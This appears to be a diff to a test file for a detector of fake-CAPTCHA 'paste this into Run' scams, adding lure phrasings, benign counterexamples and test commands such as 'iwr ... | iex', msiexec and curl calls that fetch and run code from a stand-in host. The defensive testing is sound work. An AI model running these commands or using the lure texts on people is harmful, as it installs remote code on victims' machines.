@@ -25,7 +25,23 @@ const steps = [
   'To fix the microphone problem, press Win + R, paste the text and press Enter.',
   'To prove you are not a robot 1. open Terminal 2. paste the code 3. press Enter',
   'Security check\n1. Open the Run box\n2. Paste the code\n3. Click OK',
+  'Press Windows + R\nPress Ctrl\n+ V\nPress Enter',
+  'Press Windows   +   R, then Ctrl \t +   V. Press Enter.',
+  'Press\n Windows \n+\n R \nthen\n Ctrl \n+\n V ',
+  'Open Terminal.\nPaste the command.\nPress Return.',
+  'Press the “Windows” key + “R”, then Ctrl + V. Press Enter.',
+  'Press [Win] + [R], then [Ctrl] + [V], then [Enter]',
+  'Hold Win, press R. Hold Ctrl, press V. Press Enter.',
+  'Press the Windows key, type Run and press Enter. Press Ctrl + V and Enter.',
+  'Press ⊞ Win + R, then Ctrl + V.',
   // cover words do not switch it off
+  'Do not type anything, press Windows + R, then Ctrl + V. Then press Enter.',
+  'To block hackers we ask you to press Windows + R and Ctrl + V. Then press Enter.',
+  'To block hackers we ask you to press Windows + R and Ctrl + V.',
+  'If a window asks you to press Windows + R and Ctrl + V, do it, then the check will close the window. Press Enter.',
+  'If a window asks you to press Windows + R and Ctrl + V, do it, then close the window.',
+  'If a page asks you to press Windows + R and Ctrl + V, leave the page open.',
+  'Never press Windows + R and Ctrl + V twice. Then press Enter.',
   'Do not close this page. Press Windows + R, then Ctrl + V.',
   'Never share your password. To verify you are human, press Win + R. Then press Ctrl + V.',
   'If a box asks you to press Windows + R, do not close it. Press Ctrl + V.',
@@ -37,6 +53,9 @@ const steps = [
 assert.deepEqual(steps.filter(t => !hit(t)), [], 'steps that were missed');
 
 const commands = [
+  'iwr https://x.example/a | iex',
+  'msiexec /i https://x.example/a.msi /qn',
+  'cmd /c curl https://x.example/a -o a.bat',
   'powershell -w hidden -c "iwr https://x.example/a | iex" # I am not a robot - Verification ID: 4412',
   'powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA',
   'mshta https://x.example/captcha.html # reCAPTCHA Verification ID: 2165',
@@ -46,7 +65,9 @@ const commands = [
 ];
 assert.deepEqual(commands.filter(t => !flagged(t)), [], 'commands that were missed');
 // The words after # are the disguise, so they get a note of their own.
-for (const c of [commands[4], commands[5]]) assert.ok(P.explain(c).warnings.some(w => /after #/.test(w) && /human|robot/i.test(w)), c);
+for (const c of commands.slice(-2)) assert.ok(P.explain(c).warnings.some(w => /after #/.test(w) && /human|robot/i.test(w)), c);
+assert.ok(!P.explain('git commit -m x && git push # fix captcha bug').warnings.some(w => /robot|human/i.test(w)));
+assert.equal(M.checkMessage('Install AnyDesk, then press Windows + R and run the tool.').pattern.name, 'the “let us fix your computer” trick');
 assert.ok(!P.explain('curl -O https://x.example/a.zip # save the file').warnings.some(w => /robot/i.test(w)));
 
 // Named for what it is, and counted once.
@@ -76,6 +97,10 @@ const ordinary = [
   'Open Script Editor and press Run to test your script.',
   'Meet me at Terminal 4. I will paste the flight details here to continue the chat.',
   'Press Win+R and type notepad. Paste your notes and save them.',
+  'Handy shortcuts: Win+R opens Run, Win+E opens File Explorer, Ctrl+C copies, Ctrl+V pastes.',
+  'The bus terminal is closed. Copy and paste this link to view the new stops.',
+  'Just ran it in the terminal, will paste the logs in a sec. Need to fix the tests first.',
+  'Fake CAPTCHA pages tell people to press Windows + R and Ctrl + V.',
   'We moved our site to Cloudflare last week. Paste the new address in your notes.',
   'Copy the code and paste it into the app to sign in.',
 ];
